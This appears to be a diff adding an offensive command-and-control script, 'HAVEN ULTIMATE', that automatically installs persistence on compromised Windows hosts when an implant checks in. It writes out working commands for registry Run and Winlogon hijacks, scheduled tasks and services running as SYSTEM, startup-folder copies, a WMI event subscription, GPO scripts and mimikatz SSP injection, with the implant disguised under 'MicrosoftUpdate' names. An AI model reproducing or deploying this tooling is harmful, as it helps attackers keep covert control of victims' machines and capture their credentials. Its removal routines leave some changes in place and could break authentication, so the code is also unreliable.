@@ -1,0 +1,293 @@
+# ================================================================
+# HAVEN ULTIMATE — Persistence Script
+# Automatically establishes persistent access
+# ================================================================
+
+# ─── Global Variables ────────────────────────────────────────────
+
+$persistence_installed = false;
+$persistence_methods = ["registry", "schtasks", "services", "startup", "wmi", "gpo", "ssp"];
+$persistence_installed_list = [];
+$persistence_time = 0;
+
+# ─── Event Handlers ─────────────────────────────────────────────
+
+# Install persistence when beacon comes online
+on beacon_online {
+    console("[*] Beacon online: " + $1);
+    console("[*] Installing persistence on " + $1);
+    
+    if (!$persistence_installed) {
+        install_all_persistence($1);
+    }
+}
+
+# ─── Persistence Functions ─────────────────────────────────────
+
+# Install all persistence methods
+function install_all_persistence($implant_id) {
+    console("[*] Installing all persistence methods on " + $implant_id);
+    
+    $persistence_installed_list = [];
+    $persistence_time = time();
+    
+    # Registry persistence
+    install_registry($implant_id);
+    
+    # Scheduled task
+    install_schtask($implant_id);
+    
+    # Service persistence
+    install_service($implant_id);
+    
+    # Startup folder
+    install_startup($implant_id);
+    
+    # WMI persistence
+    install_wmi($implant_id);
+    
+    # GPO persistence
+    install_gpo($implant_id);
+    
+    # SSP persistence
+    install_ssp($implant_id);
+    
+    $persistence_installed = true;
+    console("[+] Persistence installed on " + $implant_id);
+}
+
+# Install registry persistence
+function install_registry($implant_id) {
+    console("[*] Installing registry persistence on " + $implant_id);
+    
+    # Get current executable path
+    $exe_path = "C:\\Windows\\System32\\beacon.exe";
+    
+    # HKCU Run
+    beacon($implant_id, "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v MicrosoftUpdate /t REG_SZ /d \"" + $exe_path + "\" /f");
+    beacon($implant_id, "reg add HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v MicrosoftUpdate /t REG_SZ /d \"" + $exe_path + "\" /f");
+    
+    # HKCU RunOnce
+    beacon($implant_id, "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce /v MicrosoftUpdate /t REG_SZ /d \"" + $exe_path + "\" /f");
+    beacon($implant_id, "reg add HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce /v MicrosoftUpdate /t REG_SZ /d \"" + $exe_path + "\" /f");
+    
+    # Userinit
+    beacon($implant_id, "reg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v Userinit /t REG_SZ /d \"" + $exe_path + ",C:\\Windows\\System32\\userinit.exe\" /f");
+    
+    # Shell
+    beacon($implant_id, "reg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v Shell /t REG_SZ /d \"" + $exe_path + "\" /f");
+    
+    $persistence_installed_list = $persistence_installed_list + "registry";
+    console("[+] Registry persistence installed");
+}
+
+# Install scheduled task persistence
+function install_schtask($implant_id) {
+    console("[*] Installing scheduled task persistence on " + $implant_id);
+    
+    $exe_path = "C:\\Windows\\System32\\beacon.exe";
+    
+    # On logon
+    beacon($implant_id, "schtasks /create /tn MicrosoftUpdate /tr \"" + $exe_path + "\" /sc onlogon /f");
+    
+    # On startup (system)
+    beacon($implant_id, "schtasks /create /tn MicrosoftUpdateSystem /tr \"" + $exe_path + "\" /sc onstart /ru SYSTEM /f");
+    
+    # Daily
+    beacon($implant_id, "schtasks /create /tn MicrosoftUpdateDaily /tr \"" + $exe_path + "\" /sc daily /st 09:00 /f");
+    
+    # Hourly
+    beacon($implant_id, "schtasks /create /tn MicrosoftUpdateHourly /tr \"" + $exe_path + "\" /sc hourly /f");
+    
+    $persistence_installed_list = $persistence_installed_list + "schtasks";
+    console("[+] Scheduled task persistence installed");
+}
+
+# Install service persistence
+function install_service($implant_id) {
+    console("[*] Installing service persistence on " + $implant_id);
+    
+    $exe_path = "C:\\Windows\\System32\\beacon.exe";
+    
+    # Create service
+    beacon($implant_id, "sc create MicrosoftUpdate binPath= \"" + $exe_path + "\" displayName= \"Microsoft Update Service\" start= auto");
+    
+    # Create service as SYSTEM
+    beacon($implant_id, "sc create MicrosoftUpdateSystem binPath= \"" + $exe_path + "\" displayName= \"Microsoft Update System\" start= auto obj= LocalSystem");
+    
+    # Start services
+    beacon($implant_id, "sc start MicrosoftUpdate");
+    beacon($implant_id, "sc start MicrosoftUpdateSystem");
+    
+    $persistence_installed_list = $persistence_installed_list + "services";
+    console("[+] Service persistence installed");
+}
+
+# Install startup folder persistence
+function install_startup($implant_id) {
+    console("[*] Installing startup folder persistence on " + $implant_id);
+    
+    $exe_path = "C:\\Windows\\System32\\beacon.exe";
+    
+    # Copy to user startup
+    beacon($implant_id, "copy \"" + $exe_path + "\" \"C:\\Users\\%USERNAME%\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\beacon.exe\"");
+    
+    # Copy to all users startup
+    beacon($implant_id, "copy \"" + $exe_path + "\" \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\beacon.exe\"");
+    
+    # Create shortcut
+    beacon($implant_id, "powershell -command \"$ws = New-Object -ComObject WScript.Shell; $s = $ws.CreateShortcut('C:\\Users\\%USERNAME%\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\MicrosoftUpdate.lnk'); $s.TargetPath = '" + $exe_path + "'; $s.Save()\"");
+    
+    $persistence_installed_list = $persistence_installed_list + "startup";
+    console("[+] Startup folder persistence installed");
+}
+
+# Install WMI persistence
+function install_wmi($implant_id) {
+    console("[*] Installing WMI persistence on " + $implant_id);
+    
+    $exe_path = "C:\\Windows\\System32\\beacon.exe";
+    
+    # Event filter for startup
+    beacon($implant_id, "wmic /namespace:root\\subscription path __EventFilter create name=\"HAVEN_FILTER\", eventnamespace=\"root\\cimv2\", query=\"SELECT * FROM __InstanceCreationEvent WITHIN 30 WHERE TargetInstance ISA 'Win32_ProcessStartTrace' AND TargetInstance.ProcessName = 'svchost.exe'\"");
+    
+    # Command line consumer
+    beacon($implant_id, "wmic /namespace:root\\subscription path CommandLineEventConsumer create name=\"HAVEN_CONSUMER\", CommandLineTemplate=\"" + $exe_path + "\"");
+    
+    # Binding
+    beacon($implant_id, "wmic /namespace:root\\subscription path __FilterToConsumerBinding create Filter=__EventFilter.Name=\"HAVEN_FILTER\", Consumer=CommandLineEventConsumer.Name=\"HAVEN_CONSUMER\"");
+    
+    $persistence_installed_list = $persistence_installed_list + "wmi";
+    console("[+] WMI persistence installed");
+}
+
+# Install GPO persistence
+function install_gpo($implant_id) {
+    console("[*] Installing GPO persistence on " + $implant_id);
+    
+    $exe_path = "C:\\Windows\\System32\\beacon.exe";
+    
+    # GPO startup script
+    beacon($implant_id, "powershell -command \"New-GPO -Name 'HAVEN_PERSISTENCE'; Set-GPStartupScript -Name 'HAVEN_PERSISTENCE' -Script '" + $exe_path + "'\"");
+    
+    # GPO logon script
+    beacon($implant_id, "powershell -command \"Set-GPLogonScript -Name 'HAVEN_PERSISTENCE' -Script '" + $exe_path + "'\"");
+    
+    # GPO registry policy
+    beacon($implant_id, "powershell -command \"Set-GPRegistryValue -Name 'HAVEN_PERSISTENCE' -Key 'HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' -ValueName 'MicrosoftUpdate' -Type REG_SZ -Value '" + $exe_path + "'\"");
+    
+    $persistence_installed_list = $persistence_installed_list + "gpo";
+    console("[+] GPO persistence installed");
+}
+
+# Install SSP persistence
+function install_ssp($implant_id) {
+    console("[*] Installing SSP persistence on " + $implant_id);
+    
+    $dll_path = "C:\\Windows\\System32\\mimilib.dll";
+    
+    # Install via Mimikatz
+    beacon($implant_id, "mimikatz.exe misc::memssp exit");
+    
+    # Install via registry
+    beacon($implant_id, "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\" /v \"Security Packages\" /t REG_MULTI_SZ /d \"" + $dll_path + "\" /f");
+    
+    $persistence_installed_list = $persistence_installed_list + "ssp";
+    console("[+] SSP persistence installed");
+}
+
+# ─── Removal Functions ─────────────────────────────────────────
+
+# Remove all persistence
+function remove_all_persistence($implant_id) {
+    console("[*] Removing all persistence from " + $implant_id);
+    
+    remove_registry($implant_id);
+    remove_schtask($implant_id);
+    remove_service($implant_id);
+    remove_startup($implant_id);
+    remove_wmi($implant_id);
+    remove_gpo($implant_id);
+    remove_ssp($implant_id);
+    
+    $persistence_installed = false;
+    $persistence_installed_list = [];
+    console("[-] Persistence removed");
+}
+
+# Remove registry persistence
+function remove_registry($implant_id) {
+    console("[*] Removing registry persistence");
+    beacon($implant_id, "reg delete HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v MicrosoftUpdate /f");
+    beacon($implant_id, "reg delete HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v MicrosoftUpdate /f");
+    beacon($implant_id, "reg delete HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce /v MicrosoftUpdate /f");
+    beacon($implant_id, "reg delete HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce /v MicrosoftUpdate /f");
+}
+
+# Remove scheduled task persistence
+function remove_schtask($implant_id) {
+    console("[*] Removing scheduled task persistence");
+    beacon($implant_id, "schtasks /delete /tn MicrosoftUpdate /f");
+    beacon($implant_id, "schtasks /delete /tn MicrosoftUpdateSystem /f");
+    beacon($implant_id, "schtasks /delete /tn MicrosoftUpdateDaily /f");
+    beacon($implant_id, "schtasks /delete /tn MicrosoftUpdateHourly /f");
+}
+
+# Remove service persistence
+function remove_service($implant_id) {
+    console("[*] Removing service persistence");
+    beacon($implant_id, "sc delete MicrosoftUpdate");
+    beacon($implant_id, "sc delete MicrosoftUpdateSystem");
+}
+
+# Remove startup persistence
+function remove_startup($implant_id) {
+    console("[*] Removing startup persistence");
+    beacon($implant_id, "del \"C:\\Users\\%USERNAME%\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\beacon.exe\" /f /q");
+    beacon($implant_id, "del \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\beacon.exe\" /f /q");
+    beacon($implant_id, "del \"C:\\Users\\%USERNAME%\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\MicrosoftUpdate.lnk\" /f /q");
+}
+
+# Remove WMI persistence
+function remove_wmi($implant_id) {
+    console("[*] Removing WMI persistence");
+    beacon($implant_id, "wmic /namespace:root\\subscription path __EventFilter where name=\"HAVEN_FILTER\" delete");
+    beacon($implant_id, "wmic /namespace:root\\subscription path CommandLineEventConsumer where name=\"HAVEN_CONSUMER\" delete");
+}
+
+# Remove GPO persistence
+function remove_gpo($implant_id) {
+    console("[*] Removing GPO persistence");
+    beacon($implant_id, "powershell -command \"Remove-GPO -Name 'HAVEN_PERSISTENCE' -Force\"");
+}
+
+# Remove SSP persistence
+function remove_ssp($implant_id) {
+    console("[*] Removing SSP persistence");
+    beacon($implant_id, "reg delete \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\" /v \"Security Packages\" /f");
+}
+
+# ─── Commands ────────────────────────────────────────────────────
+
+# Install persistence on demand
+function persist_now($implant_id) {
+    console("[*] Installing persistence on " + $implant_id);
+    install_all_persistence($implant_id);
+}
+
+# Remove persistence
+function unpersist($implant_id) {
+    console("[*] Removing persistence from " + $implant_id);
+    remove_all_persistence($implant_id);
+}
+
+# Check persistence status
+function persist_status() {
+    console("[*] Persistence status: " + $persistence_installed);
+    console("[*] Installed methods: " + $persistence_installed_list);
+}
+
+# ─── Console Registration ──────────────────────────────────────
+
+console("[*] Persistence script loaded");
+console("[*] Commands: persist_now <implant>, unpersist <implant>, persist_status");
